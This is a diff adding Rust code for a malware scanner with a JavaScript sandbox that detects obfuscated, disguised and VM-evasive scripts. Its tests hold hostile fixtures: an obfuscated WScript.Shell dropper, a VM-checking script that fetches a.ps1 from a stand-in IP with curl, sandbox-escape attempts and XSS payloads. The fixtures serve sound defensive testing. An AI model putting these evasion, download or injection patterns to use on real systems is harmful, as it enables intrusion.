+        Some(Ok(())) => path.exists(),
+        Some(Err(e)) => !is_infected(&e),
+    };
+    bytes.fetch_add(buf.len() as u64, Relaxed);
+
+    let web = WEB_EXTS.contains(&ext);
+    let hiding = |t: &str| t.starts_with("T1027") || t == "T1140";
+    // Overlapping rules share a meaning: count each meaning once, at its highest weight. Every big web bundle has light
+    // signs, so there they count at most twice, hiding (long lines, eval, base64...) once: alone they never add up to a verdict.
+    let add = |f: &mut Finding, weight: u32, why: String, technique: &'static str| {
+        let enough = |f: &Finding| {
+            f.reasons.iter().filter(|r| r.0 == 1).count() >= 2 || hiding(technique) && f.reasons.iter().any(|r| r.0 > 0 && hiding(r.2))
+        };
+        let weight = if web && weight == 1 && enough(f) { 0 } else { weight };
+        match f.reasons.iter_mut().find(|(_, r, _)| r.ends_with(why.trim_start_matches("[sandbox] ").trim_start_matches("[decoded] "))) {
+            Some(known) if known.0 < weight => *known = (weight, why, technique),
+            Some(_) => {}
+            None => f.reasons.push((weight, why, technique)),
+        }
+    };
+
+    if known_bad(path, data, ext) {
+        add(&mut f, 10, KNOWN.into(), "");
+    }
+    if PROGRAM_EXTS.contains(&ext) && is_program(&buf) && !allowed() {
+        add(&mut f, 5, BLOCKED.into(), "");
+    } else if PROGRAM_EXTS.contains(&ext) && is_program(&buf) {
+        let mut inside = Vec::new();
+        let (reasons, read) = program::examine(path, &mut inside);
+        bytes.fetch_add(read, Relaxed);
+        for (weight, why, technique) in reasons {
+            add(&mut f, weight, why, technique);
+        }
+        f.evidence = inside;
+    }
+    if name.contains('\u{202e}') {
+        add(&mut f, 5, "right-to-left override character hides the real extension".into(), "T1036.002");
+    }
+    // Windows and Office themselves name their "recent files" shortcuts photo.png.lnk.
+    let folder = path.parent().map_or(String::new(), |p| p.to_string_lossy().to_lowercase());
+    let recent = ext == "lnk" && (folder.ends_with("\\windows\\recent") || folder.ends_with("\\office\\recent"));
+    if LURE_EXTS.contains(&prev) && RUNNABLE_EXTS.contains(&ext) && !recent {
+        add(&mut f, 4, format!("double extension .{prev}.{ext}"), "T1036.007");
+    }
+    if LURE_EXTS.contains(&ext) && is_program(&buf) {
+        add(&mut f, 5, format!("program disguised as .{ext}"), "T1036.008");
+    }
+
+    if SCRIPT_EXTS.contains(&ext) && !is_own_report(&buf) {
+        // Collapse "\\" so registry paths match whether written in a JS string or plain text.
+        let source = strip_images(&decode(&buf));
+        let text = source.to_ascii_lowercase().replace("\\\\", "\\");
+        for &(pattern, weight, why, technique) in rules() {
+            if text.contains(pattern) {
+                // In web code a telling word is only a mention, until the sandbox sees the script do it.
+                add(&mut f, if web && weight == 2 { 1 } else { weight }, why.into(), technique);
+            }
+        }
+        for &(words, weight, why, technique) in &local::lists().rules {
+            if words.split('&').all(|w| text.contains(w)) {
+                add(&mut f, weight, why.into(), technique);
+            }
+        }
+        if text.lines().any(|l| l.len() > 5000) {
+            add(&mut f, 1, "very long line (packed/obfuscated)".into(), "T1027");
+        }
+        let e = entropy(source.as_bytes());
+        if source.len() > 1024 && e > 5.6 {
+            add(&mut f, 1, format!("high entropy, {e:.1} bits/byte (encoded payload)"), "T1027");
+        }
+        indicators(&source, &mut f.indicators);
+        if text.contains("#@~^") {
+            add(&mut f, 3, "encoded with Microsoft's script encoder".into(), "T1027");
+        }
+
+        let lang = if POWERSHELL_EXTS.contains(&ext) {
+            Some(Lang::PowerShell)
+        } else {
+            VBSCRIPT_EXTS.contains(&ext).then_some(Lang::VbScript)
+        };
+        if let Some(lang) = lang {
+            // cmd.exe ignores carets: pow^ers^hell
+            let readable = if matches!(ext, "bat" | "cmd") { source.replace('^', "") } else { source };
+            let telling = |t: &str| {
+                let low = t.to_ascii_lowercase();
+                rules().iter().any(|r| r.1 >= 2 && low.contains(r.0))
+            };
+            let found = unhide(&readable, lang, &telling);
+            if found.program {
+                add(&mut f, 5, "[decoded] carries a hidden program".into(), "T1027.009");
+            }
+            let mut hid = false;
+            for layer in &found.layers {
+                let low = layer.to_ascii_lowercase();
+                indicators(layer, &mut f.indicators);
+                for rule in rules() {
+                    let Some(at) = low.find(rule.0) else { continue };
+                    // "iex" in the open is spelled out by unhide, so that alone is not hiding.
+                    let hidden = !text.contains(rule.0) && !(rule.0 == "invoke-expression" && text.contains("iex"));
+                    if hidden && rule.1 >= 2 {
+                        hid = true;
+                        let line_start = layer[..at].rfind('\n').map_or(0, |n| n + 1);
+                        let line = layer[line_start..].lines().next().unwrap_or("").trim_end();
+                        let shown = format!("decoded: {}", snippet(line, at - line_start));
+                        if f.evidence.len() < 8 && !f.evidence.contains(&shown) {
+                            f.evidence.push(shown);
+                        }
+                    }
+                    add(&mut f, rule.1, format!("[decoded] {}", rule.2), rule.3);
+                }
+            }
+            if hid {
+                add(&mut f, 2, "[decoded] disguises what it does".into(), "T1027");
+            }
+        }
+
+        // Only JS that hides something, mentions something odd or talks to Windows gets the sandbox.
+        let odd = f.reasons.iter().any(|r| hiding(r.2) || r.1 == ANTI_VM) || f.reasons.iter().map(|r| r.0).sum::<u32>() >= 2;
+        // Reading cookies and reaching the network is enough to check whether the one goes out through the other.
+        let reads_secrets = SECRETS.iter().any(|p| text.contains(p));
+        let talks = ["fetch(", "sendbeacon", "new image", "xmlhttprequest", "websocket", "('http", "(\"http", "axios"].iter().any(|p| text.contains(p));
+        if sandbox && JS_EXTS.contains(&ext) && (odd || reads_secrets && talks || WINDOWS_API.iter().any(|p| text.contains(p))) {
+            if !allowed() {
+                add(&mut f, 5, BLOCKED.into(), "");
+            }
+            let clear = f.reasons.iter().any(|r| r.0 >= 2);
+            let mut converted = None;
+            let runs = detonate(path, file_name, "pc").and_then(|mut trace| {
+                // Modern JavaScript: rewrite it once in the kind the sandbox engine reads, and run that instead.
+                if trace.contains("\nunreadable: ") && text.len() <= MAX_CONVERT && (clear || !BIG_SCAN.load(Relaxed)) {
+                    converted = Scratch::new(&detonate(path, file_name, "convert")?);
+                    if let Some(copy) = &converted {
+                        trace = detonate(&copy.0, file_name, "pc")?;
+                    }
+                }
+                let path = converted.as_ref().map_or(path, |copy| &copy.0);
+                indicators(&trace, &mut f.indicators);
+                let pc = Run::read(&trace);
+                // Hiding means acting on the real PC only, so a script that did nothing there needs no VM run.
+                let vm = if pc.acts().next().is_some() { Run::read(&detonate(path, file_name, "vm")?) } else { Run::default() };
+                Ok((vm, pc))
+            });
+            match runs {
+                Ok((vm, pc)) => {
+                    let path = converted.as_ref().map_or(path, |copy| &copy.0);
+                    if pc.unreadable {
+                        add(&mut f, 0, "[sandbox] could not run it: newer or broken JavaScript".into(), "");
+                    }
+                    f.network = pc.network.clone();
+                    f.touched = pc.touched.clone();
+                    for (rule, _, _) in vm.hits.iter().chain(&pc.hits) {
+                        add(&mut f, rule.1, format!("[sandbox] {}", rule.2), rule.3);
+                    }
+                    for line in vm.shown.iter().chain(&pc.shown) {
+                        if f.evidence.len() < 8 && !f.evidence.contains(line) {
+                            f.evidence.push(line.clone());
+                        }
+                    }
+                    let hidden = pc.hidden_from(&vm);
+                    if !hidden.is_empty() {
+                        add(&mut f, 5, EVASIVE.into(), "T1497");
+                        let mut lines: Vec<&str> = Vec::new();
+                        for (_, line) in &hidden {
+                            if lines.len() < 4 && !lines.contains(line) {
+                                lines.push(line);
+                            }
+                        }
+                        f.evidence.splice(0..0, lines.iter().map(|line| format!("real PC only: {line}")));
+                        f.triggers = find_triggers(path, file_name, &hidden);
+                    }
+                    f.chain = pc.chain();
+                }
+                Err(e) => add(&mut f, 0, format!("[sandbox] {e}"), ""),
+            }
+        }
+    }
+
+    if f.indicators.iter().any(|address| local::lists().is_bad_address(address)) {
+        add(&mut f, 10, "contacts an address on your list of bad ones".into(), "");
+    }
+    f.score = f.reasons.iter().map(|r| r.0).sum();
+    Some(f)
+}
+
+/// One sandbox run as the rules see it.
+#[derive(Default)]
+struct Run {
+    /// Every rule match in order: (rule, the line around the match, whether that line is decoded code).
+    hits: Vec<(&'static Rule, String, bool)>,
+    /// Lines worth showing as evidence.
+    shown: Vec<String>,
+    network: Vec<String>,
+    touched: Vec<&'static str>,
+    unreadable: bool,
+}
+
+impl Run {
+    fn read(trace: &str) -> Run {
+        let mut run = Run::default();
+        for line in trace.lines() {
+            let low = line.to_ascii_lowercase(); // same byte offsets as `line`
+            let code = ["eval:", "new function:", "atob:"].iter().any(|p| low.starts_with(p));
+            run.unreadable |= line.starts_with("unreadable: ");
+            let real = ["call ", "new ", "set "].iter().any(|p| low.starts_with(p));
+            for (pattern, what) in TOUCHES {
+                if !code && low.contains(pattern) && !run.touched.contains(what) {
+                    run.touched.push(what);
+                }
+            }
+            let mut matched = (line.starts_with("killed:") || line.starts_with("exit:")).then_some(0);
+            for rule in rules() {
+                let Some(at) = low.find(rule.0) else { continue };
+                // VM names in runtime values are our own fake machine; only decoded code counts.
+                if rule.2 == ANTI_VM && !code {
+                    continue;
+                }
+                run.hits.push((rule, snippet(line, at), code));
+                matched.get_or_insert(at);
+            }
+            if let Some(at) = NETWORK.iter().filter(|_| real).find_map(|p| low.find(p)) {
+                // Only what goes out counts, not where the data came from: the part after the call's name.
+                let secret = SECRETS.iter().find_map(|p| low[at..].find(p).filter(|&s| whole(&low[at + s + p.len()..], p)));
+                if secret.is_some() && (low.contains("://") || low.contains(".send(")) {
+                    run.hits.push((STEALS, snippet(line, at), code));
+                    matched.get_or_insert(at);
+                }
+                let shown: String = line.chars().take(400).collect();
+                // Using an answer, as in fetch(...).text(), is not another request.
+                let again = run.network.iter().any(|n| shown.contains(n.trim_start_matches("call ")));
+                if (low.contains("://") || low.contains(".send(")) && run.network.len() < 12 && !again {
+                    run.network.push(shown);
+                }
+            }
+            if let Some(shown) = matched.map(|at| snippet(line, at)).filter(|s| !run.shown.contains(s)) {
+                run.shown.push(shown);
+            }
+        }
+        run
+    }
+
+    /// The dangerous things the script really did: (meaning, line). The sandbox's own markers (long-sleep:) are the
+    /// way there, not the deed, and decoded code is logged even by runs that then quit without running it.
+    fn acts(&self) -> impl Iterator<Item = (&'static str, &str)> {
+        let deed = |r: &Rule, code: bool| r.1 >= 2 && !r.0.ends_with(':') && !code;
+        self.hits.iter().filter(move |h| deed(h.0, h.2)).map(|h| (h.0.2, h.1.as_str()))
+    }
+
+    fn did(&self, what: &str) -> bool {
+        self.acts().any(|(w, _)| w == what)
+    }
+
+    /// What this run did that `other` never did. One line each, the longest: Run("powershell ...") says more than
+    /// new ActiveXObject(...).
+    fn hidden_from(&self, other: &Run) -> Vec<(&'static str, &str)> {
+        let mut hidden: Vec<(&'static str, &str)> = Vec::new();
+        for (what, line) in self.acts().filter(|(w, _)| !other.did(w)) {
+            match hidden.iter_mut().find(|(w, _)| *w == what) {
+                Some(slot) if slot.1.len() < line.len() => slot.1 = line,
+                Some(_) => {}
+                None => hidden.push((what, line)),
+            }
+        }
+        hidden
+    }
+
+    /// The attack step by step, in the order it happened, each step with its most telling line.
+    fn chain(&self) -> Vec<(&'static str, String)> {
+        let mut chain: Vec<(&'static str, String)> = Vec::new();
+        for (rule, line, code) in &self.hits {
+            // Decoded code only proves hiding; what it does shows up as calls when it runs.
+            let step = if *code { "hides its code" } else { TECHNIQUES.iter().find(|t| t.0 == rule.3).map_or("", |t| t.2) };
+            match chain.iter_mut().find(|(s, _)| *s == step) {
+                _ if step.is_empty() => {}
+                Some(slot) if !code && slot.1.len() < line.len() => slot.1 = line.clone(),
+                Some(_) => {}
+                None => chain.push((step, line.clone())),
+            }
+        }
+        chain
+    }
+}
+
+/// Whether a secret is sent whole. One setting, such as process.env.API_URL, is how honest programs are set up.
+fn whole(after: &str, secret: &str) -> bool {
+    secret.ends_with('(') || !after.starts_with(['.', '['])
+}
+
+/// A temporary file that is gone once it is no longer needed.
+struct Scratch(PathBuf);
+
+impl Scratch {
+    fn new(text: &str) -> Option<Scratch> {
+        static COUNT: AtomicUsize = AtomicUsize::new(0);
+        let path = env::temp_dir().join(format!("fangscan-js-{}-{}", std::process::id(), COUNT.fetch_add(1, Relaxed)));
+        fs::write(&path, text).ok()?;
+        Some(Scratch(path))
+    }
+}
+
+impl Drop for Scratch {
+    fn drop(&mut self) {
+        let _ = fs::remove_file(&self.0);
+    }
+}
+
+/// Switches on one sandbox giveaway at a time: if the hidden behaviour stops, that is what the script checks for.
+fn find_triggers(path: &Path, file_name: &str, hidden: &[(&'static str, &str)]) -> Vec<&'static str> {
+    // At once, each run in its own JVM: one that hangs or crashes can't touch the others.
+    let runs: Vec<_> = thread::scope(|s| {
+        let threads: Vec<_> = TRAITS.iter().map(|(t, _)| s.spawn(move || detonate(path, file_name, &format!("pc+{t}")))).collect();
+        threads.into_iter().map(|t| t.join().unwrap()).collect()
+    });
+    let stops = |trace: &String| {
+        let run = Run::read(trace);
+        hidden.iter().any(|(what, _)| !run.did(what))
+    };
+    let found: Vec<_> =
+        TRAITS.iter().zip(&runs).filter(|(_, run)| run.as_ref().is_ok_and(stops)).map(|(t, _)| t.1).collect();
+    if found.is_empty() { vec!["several sandbox signs together"] } else { found }
+}
+
+/// Web addresses in `text`, defanged (hxxp, [.]) so no report ever turns one into a live link. At most 10.
+fn indicators(text: &str, out: &mut Vec<String>) {
+    let low = text.to_ascii_lowercase();
+    for (at, _) in low.match_indices(['h', 'w']) {
+        let Some(scheme) = ["https://", "http://", "wss://", "ws://"].iter().find(|s| low[at..].starts_with(**s)) else { continue };
+        let rest = &text[at + scheme.len()..];
+        let end = rest.find(|c: char| c.is_whitespace() || c.is_control() || "\"'`<>()[]{},;|\\".contains(c));
+        let url = rest[..end.unwrap_or(rest.len())].trim_end_matches('.');
+        let host = url.len() - url.find('/').map_or(0, |slash| url.len() - slash);
+        let safe = format!("{}{}{}", scheme.replacen("http", "hxxp", 1), url[..host].replace('.', "[.]"), &url[host..]);
+        if !url.is_empty() && out.len() < 10 && !out.contains(&safe) {
+            out.push(safe);
+        }
+    }
+}
+
+/// Whether the file is on the user's own list of malware hashes, %LOCALAPPDATA%\fangscan\known-bad.txt, if there is one.
+/// shortcut: files over 128 MB are not hashed, to keep memory low; hash them in pieces if such samples matter.
+fn known_bad(path: &Path, data: Option<&[u8]>, ext: &str) -> bool {
+    let list = &local::lists().bad;
+    let checked = [PROGRAM_EXTS, RUNNABLE_EXTS, SCRIPT_EXTS, LURE_EXTS].iter().any(|e| e.contains(&ext));
+    !list.is_empty()
+        && checked
+        && match data {
+            Some(d) => program::sha256(d),
+            None if fs::metadata(path).is_ok_and(|m| m.len() <= 128 << 20) => fs::read(path).ok().and_then(|d| program::sha256(&d)),
+            None => None,
+        }
+        .is_some_and(|hash| list.contains(&hash))
+}
+
+/// The JVM that runs JsBox, and its classpath.
+struct Sandbox {
+    java: PathBuf,
+    classpath: OsString,
+    /// TypeScript, which rewrites modern JavaScript.
+    converter: PathBuf,
+}
+
+/// The packaged app keeps Java and the jars beside the scanner (scanner\..\runtime, scanner\..\app);
+/// a dev build uses the system Java and javac's output from build.rs.
+fn sandbox() -> Option<&'static Sandbox> {
+    static SANDBOX: OnceLock<Option<Sandbox>> = OnceLock::new();
+    SANDBOX
+        .get_or_init(|| {
+            let app = env::current_exe().ok().and_then(|exe| Some(exe.parent()?.parent()?.to_path_buf()));
+            let packaged = app.map(|a| {
+                let java = a.join("runtime").join("bin").join("java.exe");
+                (java, vec![a.join("app").join("jsbox.jar"), a.join("app").join("rhino.jar")])
+            });
+            let dev = (
+                PathBuf::from("java"),
+                vec![PathBuf::from(env!("OUT_DIR")), Path::new(env!("CARGO_MANIFEST_DIR")).join("jsbox").join("rhino.jar")],
+            );
+            let (java, parts) = match packaged {
+                Some(p) if p.0.exists() && p.1.iter().all(|f| f.exists()) => p,
+                _ if dev.1[0].join("JsBox.class").exists() => dev,
+                _ => return None,
+            };
+            let converter = parts[1].with_file_name("typescript.js");
+            Some(Sandbox { java, classpath: env::join_paths(parts).ok()?, converter })
+        })
+        .as_ref()
+}
+
+/// Waits for a free sandbox slot: each JVM may use 256 MB, so only half as many run as there are CPU cores.
+fn slot() -> impl Drop {
+    static RUNNING: (Mutex<usize>, Condvar) = (Mutex::new(0), Condvar::new());
+    struct Slot;
+    impl Drop for Slot {
+        fn drop(&mut self) {
+            *RUNNING.0.lock().unwrap() -= 1;
+            RUNNING.1.notify_one();
+        }
+    }
+    let max = thread::available_parallelism().map_or(2, |n| (n.get() / 2).max(2));
+    *RUNNING.1.wait_while(RUNNING.0.lock().unwrap(), |n| *n >= max).unwrap() += 1;
+    Slot
+}
+
+/// Runs a JS file in the JVM sandbox on one made-up machine (see JsBox) and returns its behaviour trace, one host
+/// API call per line. However the script ends, the trace says so.
+fn detonate(path: &Path, file_name: &str, profile: &str) -> Result<String, String> {
+    let sandbox = sandbox().ok_or("JS sandbox not found")?;
+    let _slot = slot();
+    let mut child = Command::new(&sandbox.java)
+        .args(["-Xmx256m", "-XX:+UseSerialGC", "-XX:TieredStopAtLevel=1", "-cp"])
+        .arg(&sandbox.classpath)
+        .arg("JsBox")
+        .arg(path)
+        .arg(profile)
+        .arg(file_name)
+        .arg(&sandbox.converter)
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::null())
+        .spawn()
+        .map_err(|e| format!("can't start java: {e}"))?;
+    // The rule patterns: lines matching one are never dropped or cut from the trace, however much noise surrounds them.
+    let kept = rules().iter().map(|r| r.0).chain(NETWORK.iter().copied()).chain(TOUCHES.iter().map(|t| t.0));
+    let patterns: String = kept.map(|p| format!("{p}\n")).collect();
+    let _ = child.stdin.take().unwrap().write_all(patterns.as_bytes());
+    let mut stdout = child.stdout.take().unwrap();
+    // Read on another thread so a chatty script can't fill the pipe and stall until the timeout.
+    let reader = thread::spawn(move || {
+        let mut out = Vec::new();
+        let _ = stdout.read_to_end(&mut out);
+        out
+    });
+    let deadline = Instant::now() + SANDBOX_TIMEOUT;
+    let status = loop {
+        if let Some(status) = child.try_wait().map_err(|e| e.to_string())? {
+            break Some(status);
+        }
+        if Instant::now() > deadline {
+            let _ = child.kill();
+            let _ = child.wait();
+            break None;
+        }
+        thread::sleep(Duration::from_millis(20));
+    };
+    let mut trace = String::from_utf8_lossy(&reader.join().unwrap()).into_owned();
+    match status {
+        None => trace.push_str("killed: sandbox timed out\n"),
+        Some(s) if !s.success() => trace.push_str(&format!("killed: sandbox crashed ({s})\n")),
+        Some(_) => {}
+    }
+    Ok(trace)
+}
+
+/// Script text; PowerShell and WSH files are often UTF-16LE with a BOM.
+fn decode(buf: &[u8]) -> String {
+    match buf.strip_prefix(&[0xFF, 0xFE]) {
+        Some(rest) => {
+            let units: Vec<u16> = rest.chunks_exact(2).map(|c| u16::from_le_bytes([c[0], c[1]])).collect();
+            String::from_utf16_lossy(&units)
+        }
+        None => String::from_utf8_lossy(buf).into_owned(),
+    }
+}
+
+/// How base64 of PNG, JPEG, GIF, ICO and SVG data starts.
+const IMAGE_B64: &[&str] = &["iVBORw0KGgo", "/9j/", "R0lGOD", "AAABAA", "PHN2Zy"];
+
+/// The script without long base64 image runs, so embedded icons don't look like packed payloads.
+/// One pass over the text: each piece is a run of base64 characters plus the character that ends it.
+fn strip_images(text: &str) -> String {
+    let is_b64 = |c: char| c.is_ascii_alphanumeric() || "+/=".contains(c);
+    text.split_inclusive(|c: char| !is_b64(c))
+        .map(|piece| {
+            let run = piece.trim_end_matches(|c: char| !is_b64(c));
+            // A short match is ordinary text that happens to look like a prefix: keep it.
+            let image = run.len() >= 200 && IMAGE_B64.iter().any(|p| run.starts_with(p));
+            if image { &piece[run.len()..] } else { piece }
+        })
+        .collect()
+}
+
+/// A Windows (PE) or Linux (ELF) program, by its header. "MZ" alone also starts plenty of ordinary text,
+/// so a PE file must also have "PE\0\0" where its header says.
+fn is_program(buf: &[u8]) -> bool {
+    let pe_at = buf.get(0x3c..0x40).map(|b| u32::from_le_bytes([b[0], b[1], b[2], b[3]]) as usize);
+    buf.starts_with(b"\x7fELF")
+        || buf.starts_with(b"MZ") && pe_at.and_then(|at| buf.get(at..at + 4)) == Some(b"PE\0\0".as_slice())
+}
+
+/// A dashboard fangscan wrote: the exact template, with only escaped JSON (no "<") in the data slot.
+/// Its one script is ours and shows data as plain text, so skipping it stays safe even if malware copies it.
+fn is_own_report(buf: &[u8]) -> bool {
+    let (head, tail) = include_str!("dashboard.html").split_once("__FANGSCAN_DATA__").unwrap();
+    buf.len() >= head.len() + tail.len()
+        && buf.starts_with(head.as_bytes())
+        && buf.ends_with(tail.as_bytes())
+        && !buf[head.len()..buf.len() - tail.len()].contains(&b'<')
+}
+
+/// Shannon entropy in bits per byte: source code sits around 4.5-5.3, base64 or packed data goes higher.
+fn entropy(buf: &[u8]) -> f64 {
+    let mut counts = [0usize; 256];
+    for &b in buf {
+        counts[b as usize] += 1;
+    }
+    let n = buf.len() as f64;
+    counts.iter().filter(|&&c| c > 0).map(|&c| -(c as f64 / n) * (c as f64 / n).log2()).sum()
+}
+
+/// The part of a long trace line around byte offset `at`.
+fn snippet(line: &str, at: usize) -> String {
+    if line.len() <= 160 {
+        return line.to_string();
+    }
+    let lo = line.floor_char_boundary(at.saturating_sub(60));
+    let hi = line.ceil_char_boundary((at + 100).min(line.len()));
+    format!("...{}...", &line[lo..hi])
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn temp_dir(test: &str) -> PathBuf {
+        let dir = env::temp_dir().join(format!("fangscan-{test}-{}", std::process::id()));
+        fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    #[test]
+    fn flags_disguised_and_obfuscated_files() {
+        assert!(sandbox().is_some(), "JsBox.class missing: javac didn't run in build.rs");
+        let dir = temp_dir("flags");
+        let bytes = AtomicU64::new(0);
+        // Harmless dropper look-alike whose payload only exists after decoding, so "WScript.Shell" is invisible statically.
+        let codes: Vec<String> =
+            "new ActiveXObject('WScript.Shell').Run('calc.exe')".bytes().map(|b| b.to_string()).collect();
+        let dropper = dir.join("invoice.pdf.js");
+        fs::write(&dropper, format!("var c=[{}];eval(String.fromCharCode.apply(null,c));", codes.join(","))).unwrap();
+        // Smallest PE header: "MZ", the PE offset (0x40) at 0x3c, then "PE\0\0" there.
+        let mut pe = vec![0u8; 0x40];
+        pe[..2].copy_from_slice(b"MZ");
+        pe[0x3c] = 0x40;
+        pe.extend_from_slice(b"PE\0\0");
+        let fake_jpg = dir.join("photo.jpg");
+        fs::write(&fake_jpg, &pe).unwrap();
+        let csv = dir.join("cars.csv");
+        fs::write(&csv, "MZ,make,model\n1,Mazda,MX-5\n").unwrap();
+        // Windows names recent-file shortcuts this way; anywhere else the same name is a disguise.
+        let recent = dir.join("Microsoft").join("Windows").join("Recent");
+        fs::create_dir_all(&recent).unwrap();
+        for (folder, score) in [(&recent, 0), (&dir, 4)] {
+            let link = folder.join("photo.png.lnk");
+            fs::write(&link, "L").unwrap();
+            assert_eq!(scan_file(&link, true, &bytes).unwrap().score, score, "{}", link.display());
+        }
+        let clean = dir.join("app.js");
+        fs::write(&clean, "function add(a, b) { return a + b; }\nconsole.log(add(1, 2));\n").unwrap();
+
+        let d = scan_file(&dropper, true, &bytes).unwrap();
+        let why: Vec<&str> = d.reasons.iter().map(|r| r.1.as_str()).collect();
+        assert!(why.contains(&"double extension .pdf.js"), "{why:?}");
+        assert!(why.contains(&"[sandbox] runs shell commands (WScript.Shell)"), "{why:?}");
+        assert!(d.evidence.iter().any(|e| e.contains("Run(\"calc.exe\")")), "{:?}", d.evidence);
+        assert!(d.score >= MALWARE);
+        assert!(scan_file(&fake_jpg, true, &bytes).unwrap().score >= MALWARE);
+        assert_eq!(scan_file(&csv, true, &bytes).unwrap().score, 0, "text starting with MZ is not a program");
+        assert_eq!(scan_file(&clean, true, &bytes).unwrap().score, 0);
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn sandbox_blocks_java_access_and_endless_loops() {
+        let dir = temp_dir("escape");
+        let script = dir.join("escape.js");
+        fs::write(
+            &script,
+            r#"
+var escaped = [];
+try { java.lang.System.exit(1); escaped.push('java'); } catch (e) {}
+try { Packages.java.lang.System.exit(1); escaped.push('Packages'); } catch (e) {}
+try { this.constructor.constructor('return java')().lang.System.exit(1); escaped.push('ctor'); } catch (e) {}
+WScript.Echo('escaped=' + escaped.join(','));
+while (true) {}
+"#,
+        )
+        .unwrap();
+        let trace = detonate(&script, "escape.js", "pc").unwrap();
+        assert!(trace.contains("== guard security-manager"), "second wall missing, needs Java 17: {trace}");
+        assert!(trace.contains(r#"call WScript.Echo("escaped=")"#), "{trace}");
+        assert!(trace.contains("killed: instruction budget"), "{trace}");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn flags_scripts_that_hide_from_vms() {
+        let dir = temp_dir("evasive");
+        let bytes = AtomicU64::new(0);
+        // Quits on a VirtualBox model, then checks that a 10-minute sleep really took 10 minutes.
+        let script = dir.join("update.js");
+        fs::write(
+            &script,
+            r#"
+var model = '', e = new Enumerator(GetObject('winmgmts:').ExecQuery('SELECT * FROM Win32_ComputerSystem'));
+for (; !e.atEnd(); e.moveNext()) model += e.item().Model;
+if (/virtualbox|vmware/i.test(model)) WScript.Quit();
+var t = new Date();
+WScript.Sleep(600000);
+if (new Date() - t < 590000) WScript.Quit();
+new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1');
+"#,
+        )
+        .unwrap();
+        let f = scan_file(&script, true, &bytes).unwrap();
+        let why: Vec<&str> = f.reasons.iter().map(|r| r.1.as_str()).collect();
+        assert!(why.contains(&EVASIVE), "{why:?}\n{:?}", f.evidence);
+        assert!(why.contains(&"[sandbox] sleeps to outlast sandbox timeouts"), "{why:?}");
+        assert!(why.contains(&"[sandbox] checks whether it runs in a VM or sandbox"), "{why:?}");
+        assert!(f.evidence.iter().any(|e| e.starts_with("real PC only:") && e.contains("Run(\"curl")), "{:?}", f.evidence);
+        // Trigger discovery: of seven giveaways, exactly the two this script checks make it play dead.
+        assert_eq!(f.triggers, ["VM hardware model (VirtualBox)", "a sleep that ends early"]);
+        let steps: Vec<&str> = f.chain.iter().map(|c| c.0).collect();
+        assert_eq!(steps, ["checks for a sandbox", "waits out the sandbox", "runs commands"]);
+        assert_eq!(f.indicators, ["hxxp://203[.]0[.]113[.]7/a.ps1"]);
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn dashboard_cannot_be_broken_by_file_contents() {
+        let evil = Finding {
+            path: PathBuf::from(r#"C:\x\"'</script><img src=x onerror=alert(1)>.js"#),
+            inside: "</script>".into(),
+            score: 9,
+            reasons: vec![(9, "</script><script>alert(2)</script>".into(), "T1059")],
+            evidence: vec!["line\nbreak \u{2028} </SCRIPT>".into()],
+            chain: vec![("runs commands", "</script>".into())],
+            triggers: vec!["</script>"],
+            indicators: vec!["hxxp://x</script>".into()],
+            network: vec!["</script>".into()],
+            touched: vec!["</script>"],
+        };
+        let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil]);
+        let template = include_str!("dashboard.html");
+        assert_eq!(html.to_lowercase().matches("</script").count(), template.matches("</script").count());
+        assert!(!html.contains("__FANGSCAN_DATA__"));
+        assert_eq!(json_str("a\"\\<\n"), r#""a\"\\\u003c\u000a""#);
+
+        // Our own report is skipped by later scans, but not once anything with "<" sits in its data slot.
+        assert!(is_own_report(html.as_bytes()));
+        let tampered = html.replacen(r#""roots":"#, r#""x":"<script>","roots":"#, 1);
+        assert!(!is_own_report(tampered.as_bytes()));
+    }
+
+    #[test]
+    fn embedded_images_are_not_payloads() {
+        let dir = temp_dir("images");
+        let bytes = AtomicU64::new(0);
+        let alphabet = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let mut seed = 1u32;
+        let blob: String = (0..6000)
+            .map(|_| {
+                seed = seed.wrapping_mul(1664525).wrapping_add(1013904223);
+                alphabet[(seed >> 26) as usize] as char
+            })
+            .collect();
+        let icon = dir.join("gui.ps1");
+        fs::write(&icon, format!("$Icon = 'iVBORw0KGgo{blob}'\nWrite-Host 'hi'\n")).unwrap();
+        let packed = dir.join("packed.ps1");
+        fs::write(&packed, format!("$Data = '{blob}'\nWrite-Host 'hi'\n")).unwrap();
+
+        assert_eq!(scan_file(&icon, false, &bytes).unwrap().score, 0);
+        // The same blob without an image header is still treated as a packed payload.
+        assert_eq!(scan_file(&packed, false, &bytes).unwrap().score, 2);
+        assert_eq!(strip_images("see iVBORw0KGgo docs"), "see iVBORw0KGgo docs");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn every_rule_names_a_known_technique() {
+        for (pattern, _, _, technique) in rules() {
+            assert!(technique.is_empty() || TECHNIQUES.iter().any(|t| t.0 == *technique), "{pattern}: {technique}");
+        }
+        assert!(TECHNIQUES.iter().any(|t| t.0 == STEALS.3));
+        for (words, _, _, technique) in program::signs() {
+            assert!(TECHNIQUES.iter().any(|t| t.0 == *technique), "{words:?}: {technique}");
+        }
+    }
+
+    #[test]
+    fn entropy_separates_text_from_random() {
+        assert!(entropy(b"aaaaaaaa") < 0.01);
+        let all: Vec<u8> = (0..=255).collect();
+        assert!((entropy(&all) - 8.0).abs() < 1e-9);
+    }
+}
